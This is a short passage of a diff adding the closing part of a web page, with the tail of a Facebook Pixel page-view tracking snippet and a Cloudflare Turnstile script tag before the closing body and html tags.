+'https://connect.facebook.net/en_US/fbevents.js');
+fbq('init','1071959685551433');
+fbq('track','PageView');
+</script>
+<noscript><img height="1" width="1" style="display:none"
+src="https://www.facebook.com/tr?id=1071959685551433&ev=PageView&noscript=1"
+/></noscript>
+
+<script src="https://challenges.cloudflare.com/turnstile/v0/api.js?render=explicit&onload=cargaTurnstile" async defer></script>
+
+</body>
+</html>
